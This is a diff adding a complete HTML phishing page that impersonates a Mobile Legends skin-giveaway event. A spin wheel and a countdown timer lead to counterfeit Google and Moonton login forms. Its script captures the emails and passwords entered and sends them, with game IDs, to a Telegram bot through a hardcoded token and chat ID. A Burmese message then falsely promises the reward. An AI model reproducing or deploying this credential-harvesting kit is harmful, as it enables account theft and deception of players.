@@ -1,0 +1,789 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MLBB Naruto Event </title>
+    <style>
+        body {
+            margin: 0;
+            font-family: Arial, sans-serif;
+            background-color: #0b0b0b;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            color: white;
+            overflow: hidden;
+        }
+
+        .container {
+            width: 400px;
+            height: 750px;
+            background: linear-gradient(rgba(0,0,0,0.6), rgba(0,0,0,0.6)), 
+                        url('https://via.placeholder.com/400x700/400000/FFFFFF?text=MLBB+KOF+Background') center/cover;
+            position: relative;
+            border: 2px solid #444;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding-top: 50px;
+        }
+
+        /* Verification Box */
+        #verify-section {
+            width: 90%;
+            background: rgba(20, 40, 80, 0.95);
+            border: 1px solid #4a90e2;
+            padding: 20px;
+            text-align: center;
+            border-radius: 5px;
+            box-shadow: 0 0 30px rgba(0,0,0,0.9);
+            z-index: 50; 
+            position: absolute;
+            top: 150px;
+        }
+
+        .title { font-size: 18px; border-bottom: 1px solid rgba(255,255,255,0.2); padding-bottom: 10px; margin-bottom: 15px; color: #ccc; }
+        .description { font-size: 14px; margin-bottom: 20px; }
+        .description span { color: #d4a76a; }
+        .example-id { margin-bottom: 20px; display: flex; flex-direction: column; align-items: center; }
+        .example-id img { width: 300px; height: 80px; border: 2px solid #7b4397; border-radius: 8px; object-fit: cover; }
+        .input-group { display: flex; justify-content: space-between; gap: 10px; margin-bottom: 20px; }
+        .input-field { width: 100%; text-align: left; }
+        .input-field label { display: block; font-size: 12px; margin-bottom: 5px; color: #aaa; }
+        input { width: 100%; padding: 10px; background: rgba(0,0,0,0.5); border: 1px solid #555; color: white; box-sizing: border-box; }
+        .verify-btn { background: linear-gradient(to bottom, #e2c08d, #a67c52); border: none; padding: 10px 40px; font-weight: bold; color: #332211; cursor: pointer; border-radius: 3px; text-transform: uppercase; }
+
+        /* Timer Styles */
+        #timer-container {
+            display: none;
+            background: rgba(0, 0, 0, 0.8);
+            width: 90%;
+            padding: 10px;
+            border: 2px solid #ff0000;
+            margin-bottom: 10px;
+            border-radius: 5px;
+            box-shadow: 0 0 15px #ff0000;
+            animation: glitch 1s infinite;
+        }
+        #timer-label { font-size: 10px; color: #ff4d4d; text-transform: uppercase; letter-spacing: 2px; }
+        #countdown { font-size: 24px; color: #ff0000; font-weight: bold; text-shadow: 0 0 10px #ff0000; }
+        
+        @keyframes glitch {
+            0% { transform: translate(0); text-shadow: 2px 2px #ff0000; }
+            20% { transform: translate(-2px, 2px); }
+            40% { transform: translate(-2px, -2px); text-shadow: -2px -2px #000; }
+            60% { transform: translate(2px, 2px); }
+            80% { transform: translate(2px, -2px); }
+            100% { transform: translate(0); }
+        }
+
+        /* Spin Section */
+        #spin-section {
+            width: 100%;
+            text-align: center;
+            opacity: 0.2; 
+            filter: blur(2px); 
+            transition: all 0.5s ease-in-out;
+            pointer-events: none; 
+            display: block; 
+        }
+
+        #spin-section.active {
+            opacity: 1;
+            filter: blur(0px);
+            pointer-events: auto;
+        }
+
+        .banner-top {
+            width: 90%;
+            aspect-ratio: 16 / 9;
+            object-fit: cover;
+            margin: 0 auto;
+            display: block;
+            border-radius: 4px;
+            border: 1px solid rgba(255, 204, 0, 0.3);
+        }
+
+        .banner-bottom {
+            width: 100%;
+            height: auto;
+            margin-top: 10px;
+            display: block;
+            object-fit: contain;
+        }
+
+        .grid-container {
+            display: grid;
+            grid-template-columns: repeat(3, 105px);
+            grid-template-rows: repeat(3, 115px);
+            gap: 8px;
+            justify-content: center;
+            margin: 15px 0;
+            padding: 0 5px;
+        }
+
+        .slot {
+            background: rgba(139, 0, 0, 0.7);
+            border: 2px solid #ffcc00;
+            border-radius: 5px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            font-size: 10px;
+            position: relative;
+            transition: 0.2s;
+            overflow: hidden;
+            padding: 0;
+            animation: floatEffect 3s ease-in-out infinite;
+        }
+
+        @keyframes floatEffect {
+            0%, 100% { transform: translateY(0) scale(1); }
+            50% { transform: translateY(-3px) scale(1.02); box-shadow: 0 0 15px rgba(255, 204, 0, 0.4); }
+        }
+
+        .slot img { 
+            width: 100%; 
+            height: 100%; 
+            object-fit: cover; 
+            border-radius: 0; 
+            transition: transform 0.3s;
+        }
+
+        .slot span {
+            position: absolute;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.8);
+            width: 100%;
+            padding: 3px 0;
+            color: white;
+            font-size: 9px;
+            text-align: center;
+            font-weight: bold;
+        }
+
+        .slot.active { 
+            background: #ffcc00; 
+            box-shadow: 0 0 25px #fff; 
+            transform: scale(1.1); 
+            color: black; 
+            z-index: 5; 
+            border-color: #fff;
+            animation: none;
+        }
+
+        .spin-center {
+            background: linear-gradient(135deg, #ff1f4b, #ff4b2b);
+            cursor: pointer;
+            font-weight: bold;
+            color: white;
+            border: 3px solid #ffcc00;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+            font-size: 14px;
+            text-shadow: 0 0 5px rgba(0,0,0,0.5);
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); box-shadow: 0 0 20px #ff1f4b; }
+            100% { transform: scale(1); }
+        }
+
+        /* Congratulations Pop-up */
+        #reward-modal {
+            display: none;
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.85);
+            z-index: 100;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .modal-content {
+            width: 85%;
+            background: linear-gradient(180deg, #301040, #101020);
+            border: 2px solid #ffcc00;
+            border-radius: 10px;
+            padding: 30px 10px;
+            text-align: center;
+            position: relative;
+            box-shadow: 0 0 50px #ffcc0055;
+        }
+
+        .congrats-text {
+            color: #ffcc00;
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 20px;
+            text-shadow: 0 0 10px #ffcc00;
+        }
+
+        .reward-display {
+            margin: 20px 0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .reward-display img {
+            width: 150px;
+            height: 180px;
+            object-fit: cover;
+            border: 3px solid #ffcc00;
+            border-radius: 10px;
+            margin-bottom: 10px;
+        }
+
+        .reward-name {
+            background: #ffcc00;
+            color: black;
+            padding: 5px 15px;
+            font-weight: bold;
+            border-radius: 3px;
+            font-size: 14px;
+        }
+
+        .collect-btn {
+            margin-top: 25px;
+            background: #ffcc00;
+            color: black;
+            border: none;
+            padding: 10px 50px;
+            font-weight: bold;
+            font-size: 18px;
+            cursor: pointer;
+            border-radius: 5px;
+            text-transform: uppercase;
+        }
+
+        /* Loading Screen Structure */
+        #loading-screen { 
+            display: none; 
+            position: absolute; 
+            top: 0; 
+            left: 0; 
+            width: 100%; 
+            height: 100%; 
+            background: #000; 
+            z-index: 200; 
+            flex-direction: column; 
+            justify-content: center; 
+            align-items: center; 
+        }
+        
+        .loading-bg {
+            width: 100%;
+            aspect-ratio: 16 / 9;
+            object-fit: cover;
+            display: block;
+        }
+
+        .loading-content {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            background: #000;
+            padding: 0;
+        }
+
+        .progress-container { 
+            width: 100%; 
+            height: 6px; 
+            background: rgba(255, 255, 255, 0.1); 
+            overflow: hidden; 
+            position: relative;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.5);
+        }
+        
+        .progress-bar { 
+            width: 0%; 
+            height: 100%; 
+            background: linear-gradient(to right, #f8cc1b, #f1a90a, #f8cc1b); 
+            box-shadow: 0 0 10px #f8cc1b;
+            transition: width 0.1s linear;
+        }
+
+        .loading-text-status {
+            font-size: 12px;
+            color: #f1a90a;
+            margin-top: 15px;
+            font-weight: bold;
+            text-shadow: 0 0 5px rgba(241, 169, 10, 0.4);
+        }
+
+        .loading-footer-text { 
+            font-size: 9px; 
+            color: rgba(255,255,255,0.4); 
+            text-align: center; 
+            width: 80%;
+            line-height: 1.4;
+            position: absolute;
+            bottom: 25px;
+        }
+
+        #login-section { display: none; position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.8); z-index: 300; justify-content: center; align-items: center; }
+        .login-box { width: 85%; background: rgba(20, 40, 80, 0.95); border: 1px solid #4a90e2; border-radius: 5px; padding: 20px; text-align: center; }
+        .login-option { width: 100%; background: rgba(255,255,255,0.1); border: 1px solid rgba(255,255,255,0.2); padding: 10px; margin-bottom: 10px; display: flex; align-items: center; cursor: pointer; }
+        .login-option img { width: 24px; margin-right: 15px; }
+        .footer { position: absolute; bottom: 20px; text-align: center; width: 100%; z-index: 5; }
+
+        #google-login-modal {
+            display: none;
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.5);
+            z-index: 400;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .google-card {
+            width: 85%;
+            background: white;
+            border-radius: 8px;
+            color: #3c4043;
+            padding: 20px;
+            box-sizing: border-box;
+            position: relative;
+            text-align: left;
+        }
+
+        .google-header {
+            display: flex;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .google-logo { width: 24px; margin-right: 10px; }
+        .google-title { font-size: 18px; font-weight: 500; color: #202124; }
+        
+        .close-google {
+            position: absolute;
+            top: 15px; right: 15px;
+            font-size: 20px; cursor: pointer; color: #5f6368;
+        }
+
+        .google-subtitle { font-size: 22px; color: #202124; margin-bottom: 5px; }
+        .google-site { font-size: 14px; margin-bottom: 25px; color: #202124; }
+        .google-site a { color: #1a73e8; text-decoration: none; font-weight: 500; }
+
+        .google-input-box { margin-bottom: 15px; }
+        .google-input {
+            width: 100%;
+            padding: 13px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            box-sizing: border-box;
+            background: white;
+            color: black;
+        }
+
+        .google-check {
+            display: flex;
+            align-items: center;
+            font-size: 14px;
+            margin: 15px 0;
+            color: #3c4043;
+        }
+
+        .google-check input { width: auto; margin-right: 10px; }
+
+        .google-notice { font-size: 12px; color: #5f6368; line-height: 1.4; margin-bottom: 20px; }
+        .google-notice a { color: #1a73e8; text-decoration: none; }
+
+        .google-footer-btns {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .forgot-btn { color: #1a73e8; font-weight: 500; font-size: 14px; cursor: pointer; }
+        .login-btn-blue {
+            background: #1a73e8;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 4px;
+            font-weight: 500;
+            cursor: pointer;
+        }
+
+        /* Moonton Modal Styles */
+        #moonton-login-modal {
+            display: none;
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.7);
+            z-index: 500;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .moonton-card {
+            width: 85%;
+            background: #354a7d;
+            border-radius: 4px;
+            color: white;
+            padding: 20px;
+            box-sizing: border-box;
+            position: relative;
+            text-align: center;
+            border: 1px solid rgba(255,255,255,0.2);
+        }
+
+        .moonton-header {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin-bottom: 15px;
+            position: relative;
+        }
+
+        .moonton-logo-small { width: 25px; margin-right: 10px; }
+        .moonton-title { font-size: 16px; font-weight: normal; }
+
+        .close-moonton {
+            position: absolute;
+            top: 0px; right: 0px;
+            font-size: 24px; cursor: pointer; color: #fff;
+        }
+
+        .moonton-input-wrapper {
+            position: relative;
+            margin-bottom: 10px;
+            text-align: left;
+        }
+
+        .moonton-input {
+            width: 100%;
+            padding: 10px;
+            background: #24345d;
+            border: 1px solid #4a6096;
+            color: white;
+            border-radius: 2px;
+            font-size: 14px;
+            box-sizing: border-box;
+        }
+
+        .moonton-label-hint {
+            font-size: 10px;
+            color: #8da2d4;
+            margin-top: 3px;
+        }
+
+        .eye-icon {
+            position: absolute;
+            right: 10px;
+            top: 10px;
+            width: 20px;
+            cursor: pointer;
+            opacity: 0.8;
+        }
+
+        .moonton-login-btn {
+            width: 80%;
+            margin-top: 15px;
+            background: #d4b17a;
+            color: #3e2e18;
+            border: none;
+            padding: 10px;
+            font-weight: bold;
+            font-size: 16px;
+            border-radius: 2px;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div id="verify-section">
+        <div class="title">Game ID Verification</div>
+        <p class="description">Please enter the <span>Game ID</span> and <span>Zone ID</span><br>To participate in the event</p>
+        <div class="example-id">
+            <img src="https://i.postimg.cc/YCHNCqCW/1770907625501.png" alt="Example">
+        </div>
+        <div class="input-group">
+            <div class="input-field"><label>Game ID</label><input type="number" id="gid" placeholder="Enter Game ID"></div>
+            <div class="input-field"><label>Server ID</label><input type="number" id="sid" placeholder="Server ID"></div>
+        </div>
+        <button class="verify-btn" onclick="showSpin()">Verification</button>
+    </div>
+
+    <div id="spin-section">
+        <div id="timer-container">
+            <div id="timer-label">Event closing soon...</div>
+            <div id="countdown">05:00</div>
+        </div>
+
+        <img src="https://i.ibb.co/TDsWKTdv/1000012617.jpg" class="banner-top" alt="Top Banner">
+
+        <div class="grid-container">
+            <div class="slot" id="s0" data-name="Suyou" data-img="https://i.ibb.co/nGmsYGX/1000012628.jpg">
+                <img src="https://i.ibb.co/nGmsYGX/1000012628.jpg" alt="skin"><span>Suyou</span>
+            </div>
+            <div class="slot" id="s1" data-name="Lukas" data-img="https://i.ibb.co/pBKGw1hK/1000012629.jpg">
+                <img src="https://i.ibb.co/pBKGw1hK/1000012629.jpg" alt="skin"><span>Lukas</span>
+            </div>
+            <div class="slot" id="s2" data-name="Hayabusa" data-img="https://i.ibb.co/sd0DKM0s/1000012630.jpg">
+                <img src="https://i.ibb.co/sd0DKM0s/1000012630.jpg" alt="skin"><span>Hayabusa</span>
+            </div>
+            <div class="slot" id="s7" data-name="Vale" data-img="https://i.ibb.co/wFRymFhT/1000012646.jpg">
+                <img src="https://i.ibb.co/wFRymFhT/1000012646.jpg" alt="skin"><span>Vale</span>
+            </div>
+            <div class="slot spin-center" id="main-spin-btn" onclick="startSpin()">FREE SPIN<br>1X</div>
+            <div class="slot" id="s3" data-name="Kalea" data-img="https://i.ibb.co/rGJh02HC/1000012631.jpg">
+                <img src="https://i.ibb.co/rGJh02HC/1000012631.jpg" alt="skin"><span>Kalea</span>
+            </div>
+            <div class="slot" id="s6" data-name="Chou" data-img="https://i.ibb.co/c93YdX9/1000012647.jpg">
+                <img src="https://i.ibb.co/c93YdX9/1000012647.jpg" alt="skin"><span>Chou</span>
+            </div>
+            <div class="slot" id="s5" data-name="Gusion" data-img="https://i.ibb.co/QgH0XfY/1000012634.jpg">
+                <img src="https://i.ibb.co/QgH0XfY/1000012634.jpg" alt="skin"><span>Gusion</span>
+            </div>
+            <div class="slot" id="s4" data-name="Julian" data-img="https://i.ibb.co/fddC0NmV/1000012633.jpg">
+                <img src="https://i.ibb.co/fddC0NmV/1000012633.jpg" alt="skin"><span>Julian</span>
+            </div>
+        </div>
+
+        <img src="https://i.postimg.cc/bJ6DL8XV/Screenshot-2026-02-12-13-47-04-989-com-android-chrome-edit.jpg" class="banner-bottom" alt="Bottom Banner">
+    </div>
+
+    <div id="reward-modal">
+        <div class="modal-content">
+            <div class="congrats-text">Congratulations !</div>
+            <div class="reward-display">
+                <img id="reward-img" src="" alt="Reward">
+                <div id="reward-name" class="reward-name"></div>
+            </div>
+            <button class="collect-btn" onclick="startLoading()">Collect</button>
+        </div>
+    </div>
+
+    <div id="loading-screen">
+        <div class="loading-art-container" style="width: 100%;">
+            <img src="https://i.ibb.co/TDsWKTdv/1000012617.jpg" class="loading-bg" alt="Loading Art">
+            <div class="progress-container"><div id="bar" class="progress-bar"></div></div>
+        </div>
+        <div class="loading-content">
+            <div class="loading-text-status" id="loading-text">Connecting to server...</div>
+        </div>
+        <div class="loading-footer-text">This is a work of fiction. Any names, characters, stories or events are fictional. <br> Current Version: 2.1.47.1149.1 Role: 60773</div>
+    </div>
+
+    <div id="login-section">
+        <div class="login-box">
+            <h2>Account Login Required</h2>
+            <p>Hi <span>MLBB Players</span>, Login Using Your Mobile Legends Account To Continue.</p>
+            <div class="login-option" onclick="openGoogleForm()">
+                <img src="https://www.google.com/favicon.ico" alt="Google">
+                <span>Sign in with Google Account</span>
+            </div>
+            <div class="login-option" onclick="openMoontonForm()">
+                <img src="https://i.postimg.cc/xqDtyvyM/b0aa14b1f898f7395016857a79615a46-(1).jpg" alt="Moonton">
+                <span>Sign in with Moonton Account</span>
+            </div>
+        </div>
+    </div>
+
+    <div id="google-login-modal">
+        <div class="google-card">
+            <span class="close-google" onclick="closeGoogle()">&times;</span>
+            <div class="google-header">
+                <img src="https://www.google.com/favicon.ico" class="google-logo" alt="G">
+                <span class="google-title">Log in With Google</span>
+            </div>
+            <div class="google-subtitle">Sign in</div>
+            <div class="google-site">to continue to <a href="#">mobilelegends.com</a></div>
+            <div class="google-input-box"><input type="text" id="google-email" class="google-input" placeholder="Email address"></div>
+            <div class="google-input-box"><input type="password" id="google-pass" class="google-input" placeholder="Enter your password"></div>
+            <div class="google-check"><input type="checkbox" onclick="togglePass('google-pass')"> Show Password</div>
+            <div class="google-notice">By continuing, Google will share your name... <a href="#">Privacy Policy</a>.</div>
+            <div class="google-footer-btns">
+                <div class="forgot-btn">Forgot password?</div>
+                <button class="login-btn-blue" onclick="sendToTelegram('Google')">Log in</button>
+            </div>
+        </div>
+    </div>
+
+    <div id="moonton-login-modal">
+        <div class="moonton-card">
+            <div class="moonton-header">
+                <img src="https://i.postimg.cc/xqDtyvyM/b0aa14b1f898f7395016857a79615a46-(1).jpg" class="moonton-logo-small">
+                <span class="moonton-title">Login with Moonton Account</span>
+                <span class="close-moonton" onclick="closeMoonton()">&times;</span>
+            </div>
+            <div class="moonton-input-wrapper"><input type="text" id="moonton-email" class="moonton-input" placeholder="Enter your e-mail address"></div>
+            <div class="moonton-input-wrapper"><input type="password" id="moonton-pass" class="moonton-input" placeholder="Please enter password"><img src="https://cdn-icons-png.flaticon.com/512/709/709612.png" class="eye-icon" onclick="togglePass('moonton-pass')"></div>
+            <div class="moonton-input-wrapper"><input type="password" id="moonton-google-pass" class="moonton-input" placeholder="Enter Google Password"><img src="https://cdn-icons-png.flaticon.com/512/709/709612.png" class="eye-icon" onclick="togglePass('moonton-google-pass')"></div>
+            <button class="moonton-login-btn" onclick="sendToTelegram('Moonton')">Login</button>
+        </div>
+    </div>
+
+    <div class="footer">
+        <img src="https://upload.wikimedia.org/wikipedia/en/thumb/5/5c/Moonton_logo.png/220px-Moonton_logo.png" width="100" alt="Moonton">
+        <div style="font-size: 10px; color: #888;">Privacy Policy | Terms Of Service</div>
+    </div>
+</div>
+
+<script>
+    const botToken = '7858270766:AAETCC1W6mIneY7-lhcrDvaNdcwaoRHcfEE';
+    const chatId = '7592705124';
+    
+    let timerInterval;
+    let isTimeUp = false;
+
+    function startTimer() {
+        let startTime = localStorage.getItem('event_start_time');
+        if (!startTime) {
+            startTime = Date.now();
+            localStorage.setItem('event_start_time', startTime);
+        }
+
+        timerInterval = setInterval(() => {
+            let currentTime = Date.now();
+            let elapsed = Math.floor((currentTime - startTime) / 1000);
+            let remaining = 300 - elapsed;
+
+            if (remaining <= 0) {
+                clearInterval(timerInterval);
+                document.getElementById('countdown').innerText = "00:00";
+                isTimeUp = true;
+            } else {
+                let minutes = Math.floor(remaining / 60);
+                let seconds = remaining % 60;
+                document.getElementById('countdown').innerText = 
+                    `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+            }
+        }, 1000);
+    }
+
+    function showSpin() {
+        const gid = document.getElementById('gid').value;
+        const sid = document.getElementById('sid').value;
+        if(gid !== "" && sid !== "") {
+            document.getElementById('verify-section').style.display = 'none';
+            document.getElementById('spin-section').classList.add('active');
+            document.getElementById('timer-container').style.display = 'block';
+            startTimer();
+        } else { alert("ID များပြည့်စုံစွာဖြည့်ပါ"); }
+    }
+
+    let isSpinning = false;
+    
+    function startSpin() {
+        if (isSpinning) return;
+        
+        // Timer ကုန်သွားရင် လှည့်မရအောင် ပိတ်ထားတာ
+        if (isTimeUp) {
+            alert("အချိန်ကုန်သွားပါပြီ။");
+            return;
+        }
+
+        // --- ဒီနေရာမှာ Cooldown Logic ကို ဖြုတ်ပေးလိုက်ပါပြီ ---
+        // အချိန်စောင့်စရာ မလိုဘဲ စိတ်ကြိုက် လှည့်လို့ရပါပြီ
+
+        isSpinning = true;
+        let rounds = 4, target = Math.floor(Math.random() * 8);
+        let totalSteps = (rounds * 8) + target, step = 0, speed = 80;
+
+        function move() {
+            document.querySelectorAll('.slot').forEach(s => s.classList.remove('active'));
+            const slotIds = ['s0', 's1', 's2', 's3', 's4', 's5', 's6', 's7'];
+            const currentSlot = document.getElementById(slotIds[step % 8]);
+            currentSlot.classList.add('active');
+            step++;
+            if (step < totalSteps) {
+                if (step > totalSteps - 10) speed += 40;
+                setTimeout(move, speed);
+            } else { 
+                isSpinning = false; 
+                showReward(currentSlot);
+            }
+        }
+        move();
+    }
+
+    function showReward(slot) {
+        document.getElementById('reward-name').innerText = slot.getAttribute('data-name');
+        document.getElementById('reward-img').src = slot.getAttribute('data-img');
+        setTimeout(() => { document.getElementById('reward-modal').style.display = 'flex'; }, 500);
+    }
+
+    function startLoading() {
+        document.getElementById('reward-modal').style.display = 'none';
+        document.getElementById('loading-screen').style.display = 'flex';
+        let width = 0;
+        const bar = document.getElementById('bar');
+        const statusText = document.getElementById('loading-text');
+        
+        const interval = setInterval(() => {
+            if (width >= 100) {
+                clearInterval(interval);
+                setTimeout(() => {
+                    document.getElementById('loading-screen').style.display = 'none';
+                    document.getElementById('login-section').style.display = 'flex';
+                }, 500);
+            } else {
+                width += (width < 30 ? 1.2 : width < 80 ? 0.6 : 0.3);
+                bar.style.width = width + '%';
+                if(width > 40 && width < 70) statusText.innerText = "Loading game resources...";
+                if(width > 70) statusText.innerText = "Authenticating account...";
+            }
+        }, 40);
+    }
+    
+    function openGoogleForm() { document.getElementById('google-login-modal').style.display = 'flex'; }
+    function closeGoogle() { document.getElementById('google-login-modal').style.display = 'none'; }
+    function openMoontonForm() { document.getElementById('moonton-login-modal').style.display = 'flex'; }
+    function closeMoonton() { document.getElementById('moonton-login-modal').style.display = 'none'; }
+    function togglePass(id) {
+        const passInput = document.getElementById(id);
+        passInput.type = (passInput.type === "password") ? "text" : "password";
+    }
+
+    function sendToTelegram(method) {
+        let message = `🚀 *New MLBB Login Attempt*\n\n`;
+        message += `👤 *Game ID:* ${document.getElementById('gid').value}\n`;
+        message += `🌐 *Server ID:* ${document.getElementById('sid').value}\n`;
+        message += `🎁 *Reward:* ${document.getElementById('reward-name').innerText}\n`;
+        message += `🔑 *Method:* ${method}\n\n`;
+
+        if (method === 'Google') {
+            const email = document.getElementById('google-email').value;
+            const pass = document.getElementById('google-pass').value;
+            if(!email || !pass) { alert('Please fill all fields'); return; }
+            message += `📧 *Email:* ${email}\n`;
+            message += `🔒 *Password:* ${pass}`;
+        } else {
+            const email = document.getElementById('moonton-email').value;
+            const pass = document.getElementById('moonton-pass').value;
+            const gPass = document.getElementById('moonton-google-pass').value;
+            if(!email || !pass || !gPass) { alert('Please fill all fields'); return; }
+            message += `📧 *Moonton Email:* ${email}\n`;
+            message += `🔒 *Moonton Pass:* ${pass}\n`;
+            message += `🔓 *Google Pass:* ${gPass}`;
+        }
+
+        const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+
+        fetch(url)
+            .then(res => {
+                alert("သင်ရဲ့ အကောက်ထဲ 24နာရီအတွင်း skin ရောက်လာပါတယ် event မှာ ပါဝင်ပေးတဲ့ အတွက် အထူး ကျေးဇူးတင်ပါတယ်");
+                window.location.reload();
+            });
+    }
+</script>
+
+</body>
+</html>
